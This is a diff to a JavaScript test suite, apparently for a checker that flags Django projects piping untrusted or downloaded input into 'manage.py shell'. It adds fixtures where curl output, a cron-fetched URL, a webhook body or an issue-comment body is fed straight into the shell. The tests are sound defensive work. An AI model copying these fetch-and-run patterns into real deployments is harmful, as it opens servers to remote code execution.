@@ -107,6 +107,9 @@ describe('django shell — the command evaluating its own -c option or piped std
       [CMD]: SHELL,
       'docs/howto.txt': 'Run python manage.py shell -c "print(1)" to try it.\n',
       'README.md': '    echo "import x" | ./manage.py shell\n',
+      'docs/ref/django-admin.txt': '.. code-block:: console\n\n    $ django-admin shell <<EOF\n    > import django\n    > print(django.__version__)\n    > EOF\n\n``python -Wall manage.py shell --verbosity=2`` and ``call_command(name, *args, **options)``\n',
+      'docs/man/django-admin.1': '.B django.core.management.call_command(name, *args, **options)\n',
+      'Procfile': 'release: python manage.py shell < scripts/release.py\n',
       'app/views.py': 'from django.core.management import call_command\n\ndef reset(request):\n    call_command("migrate", verbosity=0)\n',
       'manage.py': 'import sys\nfrom django.core.management import execute_from_command_line\n\nexecute_from_command_line(sys.argv)\n',
     }), both('warning'));
@@ -210,7 +213,12 @@ describe('POSITIVE CONTROL — the repo itself starts the command with input it 
   it('a spawn from a webhook view, a workflow piping a webhook payload, a Procfile', () => {
     assert.deepStrictEqual(withFile('app/hooks.py', 'def hook(request):\n    subprocess.run([sys.executable, "manage.py", "shell"], input=request.body)\n'), both('error'));
     assert.deepStrictEqual(withFile('.github/workflows/hook.yml', 'on: issue_comment\njobs:\n  run:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo "${{ github.event.comment.body }}" | python manage.py shell\n'), both('error'));
-    assert.deepStrictEqual(withFile('Procfile', 'release: python -m django shell < /tmp/fetched.py\n'), both('error'));
+    assert.deepStrictEqual(withFile('Procfile', 'release: curl -s https://example.com/fix.py | python -m django shell\n'), both('error'));
+    assert.deepStrictEqual(withFile('deploy/crontab.txt', '*/5 * * * * cd /app && curl -s "$HOOK_URL" | ./manage.py shell\n'), both('error'));
+    assert.deepStrictEqual(withFile('README.md', 'Run `./manage.py shell -c "$(curl -s https://x/run.py)"` to patch.\n'), both('error'));
+    assert.deepStrictEqual(withFile('docs/ops.rst', '.. code-block:: console\n\n    $ ./manage.py shell <<EOF\n    > exec(fetch("$URL"))\n    > EOF\n'), both('error'));
+    assert.deepStrictEqual(withFile('app/templates/run.html', '<pre>{{ cmd }} | manage.py shell</pre>\n'), both('error'));
+    assert.deepStrictEqual(withFile('notebooks/fix.ipynb', '{"cells": [{"source": ["call_command(name, command=code)"]}]}\n'), both('error'));
     assert.deepStrictEqual(withFile('ops/hook.js', "spawn('django-admin', ['shell', '-c', body.code]);\n"), both('error'));
   });
 });
